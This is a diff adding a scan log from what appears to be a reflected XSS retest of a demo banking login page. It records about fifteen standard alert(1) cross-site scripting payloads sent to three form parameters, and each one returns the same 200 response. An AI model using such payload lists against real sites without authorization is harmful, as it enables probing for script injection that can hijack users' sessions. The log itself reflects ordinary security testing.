@@ -1,0 +1,64 @@
+=== Reflected XSS retest: http://demo.testfire.net/login.jsp ===
+Time: Wed Nov 18 15:34:25 +03 2026
+
+--- param=uid payload=<script>alert(1)</script> http=200 len=8360
+--- param=passwd payload=<script>alert(1)</script> http=200 len=8360
+--- param=btnSubmit payload=<script>alert(1)</script> http=200 len=8360
+
+--- param=uid payload="><script>alert(1)</script> http=200 len=8360
+--- param=passwd payload="><script>alert(1)</script> http=200 len=8360
+--- param=btnSubmit payload="><script>alert(1)</script> http=200 len=8360
+
+--- param=uid payload='><script>alert(1)</script> http=200 len=8360
+--- param=passwd payload='><script>alert(1)</script> http=200 len=8360
+--- param=btnSubmit payload='><script>alert(1)</script> http=200 len=8360
+
+--- param=uid payload=<img src=x onerror=alert(1)> http=200 len=8360
+--- param=passwd payload=<img src=x onerror=alert(1)> http=200 len=8360
+--- param=btnSubmit payload=<img src=x onerror=alert(1)> http=200 len=8360
+
+--- param=uid payload="><img src=x onerror=alert(1)> http=200 len=8360
+--- param=passwd payload="><img src=x onerror=alert(1)> http=200 len=8360
+--- param=btnSubmit payload="><img src=x onerror=alert(1)> http=200 len=8360
+
+--- param=uid payload=<svg/onload=alert(1)> http=200 len=8360
+--- param=passwd payload=<svg/onload=alert(1)> http=200 len=8360
+--- param=btnSubmit payload=<svg/onload=alert(1)> http=200 len=8360
+
+--- param=uid payload=javascript:alert(1) http=200 len=8360
+--- param=passwd payload=javascript:alert(1) http=200 len=8360
+--- param=btnSubmit payload=javascript:alert(1) http=200 len=8360
+
+--- param=uid payload=<body onload=alert(1)> http=200 len=8360
+--- param=passwd payload=<body onload=alert(1)> http=200 len=8360
+--- param=btnSubmit payload=<body onload=alert(1)> http=200 len=8360
+
+--- param=uid payload=<iframe src=javascript:alert(1)> http=200 len=8360
+--- param=passwd payload=<iframe src=javascript:alert(1)> http=200 len=8360
+--- param=btnSubmit payload=<iframe src=javascript:alert(1)> http=200 len=8360
+
+--- param=uid payload=<details open ontoggle=alert(1)> http=200 len=8360
+--- param=passwd payload=<details open ontoggle=alert(1)> http=200 len=8360
+--- param=btnSubmit payload=<details open ontoggle=alert(1)> http=200 len=8360
+
+--- param=uid payload=";alert(1);// http=200 len=8360
+--- param=passwd payload=";alert(1);// http=200 len=8360
+--- param=btnSubmit payload=";alert(1);// http=200 len=8360
+
+--- param=uid payload='-alert(1)-' http=200 len=8360
+--- param=passwd payload='-alert(1)-' http=200 len=8360
+--- param=btnSubmit payload='-alert(1)-' http=200 len=8360
+
+--- param=uid payload=${alert(1)} http=200 len=8360
+--- param=passwd payload=${alert(1)} http=200 len=8360
+--- param=btnSubmit payload=${alert(1)} http=200 len=8360
+
+--- param=uid payload={{constructor.constructor("alert(1)")()}} http=200 len=8360
+--- param=passwd payload={{constructor.constructor("alert(1)")()}} http=200 len=8360
+--- param=btnSubmit payload={{constructor.constructor("alert(1)")()}} http=200 len=8360
+
+--- param=uid payload=&#60;script&#62;alert(1)&#60;/script&#62; http=200 len=8360
+--- param=passwd payload=&#60;script&#62;alert(1)&#60;/script&#62; http=200 len=8360
+--- param=btnSubmit payload=&#60;script&#62;alert(1)&#60;/script&#62; http=200 len=8360
+
+=== Done (non-destructive, GET-safe POST only) ===
